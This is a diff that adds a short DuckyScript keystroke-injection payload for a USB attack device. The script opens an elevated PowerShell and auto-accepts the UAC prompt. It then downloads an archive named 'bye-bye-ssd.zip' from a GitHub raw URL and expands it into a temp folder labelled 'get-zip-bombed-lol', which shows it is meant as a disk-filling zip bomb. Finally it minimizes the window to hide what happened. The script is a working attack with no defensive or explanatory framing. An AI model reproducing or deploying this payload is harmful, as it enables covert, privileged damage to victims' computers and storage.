@@ -1,0 +1,15 @@
+REM startup delay
+DELAY 300
+GUI r
+DELAY 500
+STRING powershell Start-Process powershell -Verb runAs
+ENTER
+DELAY 2000
+ALT y
+DELAY 2000
+STRING Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/pd2210020-hash/why-is-my-ssd-100c/main/bye-bye-ssd.zip' -OutFile "$env:TEMP\bye-bye-ssd.zip"; Expand-Archive -Path "$env:TEMP\bye-bye-ssd.zip" -DestinationPath "$env:TEMP\get-zip-bombed-lol" -Force
+ENTER
+DELAY 3000
+ALT SPACE
+DELAY 150
+STRING n
